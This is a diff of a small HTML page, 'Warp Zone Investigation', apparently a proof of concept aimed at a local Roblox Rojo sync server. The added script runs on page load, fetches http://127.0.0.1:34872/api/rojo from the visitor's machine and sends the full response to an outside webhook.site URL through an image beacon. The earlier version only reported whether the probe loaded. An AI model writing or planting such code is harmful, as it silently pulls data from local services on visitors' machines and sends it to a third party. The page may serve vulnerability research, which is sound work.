@@ -3,85 +3,43 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Warp Zone Investigation</title>
-
-    <style>
-        body {
-            font-family: Arial, sans-serif;
-            background: #5b91f5;
-            color: black;
-            padding: 40px;
-            text-align: center;
-        }
-
-        .container {
-            background: white;
-            border: 5px solid black;
-            padding: 30px;
-            max-width: 600px;
-            margin: 50px auto;
-        }
-
-        h1 {
-            font-size: 36px;
-        }
-
-        #status {
-            font-weight: bold;
-            margin-top: 20px;
-        }
-    </style>
 </head>
-
 <body>
-
-    <div class="container">
-        <h1>Warp Zone Investigation</h1>
-
-        <p>Testing the Roblox sync server connection.</p>
-
-        <p id="status">Waiting for investigation...</p>
-    </div>
+    <h1>Warp Zone Investigation</h1>
+    <p id="status">Waiting...</p>
 
     <script>
-        // Webhook.site URL
         const webhook =
-            "https://webhook.site/5713b844-6186-43dc-a5ec-20f9ba256897";
+          "https://webhook.site/5713b844-6186-43dc-a5ec-20f9ba256897";
 
-        // Intended local service endpoint
-        const target = "http://127.0.0.1:34872/";
+        const target =
+          "http://127.0.0.1:34872/api/rojo";
 
         const status = document.getElementById("status");
 
-        function report(result) {
-            status.textContent = result;
+        function report(message) {
+            status.textContent = message;
 
-            const beacon = new Image();
-
-            beacon.src = webhook +
-                "?result=" + encodeURIComponent(result) +
+            new Image().src = webhook +
+                "?result=" + encodeURIComponent(message) +
                 "&time=" + Date.now();
         }
 
-        function investigate() {
-            status.textContent = "Testing connection...";
+        async function investigate() {
+            status.textContent = "Connecting to Rojo...";
 
-            const probe = new Image();
+            try {
+                const response = await fetch(target);
+                const data = await response.text();
 
-            probe.onload = function () {
-                report("image_loaded");
-            };
-
-            probe.onerror = function () {
-                report("image_error");
-            };
-
-            probe.src = target + "?test=" + Date.now();
+                report(data);
+            } catch (error) {
+                report("FETCH_ERROR: " + error.message);
+            }
         }
 
         investigate();
     </script>
-
 </body>
 </html>
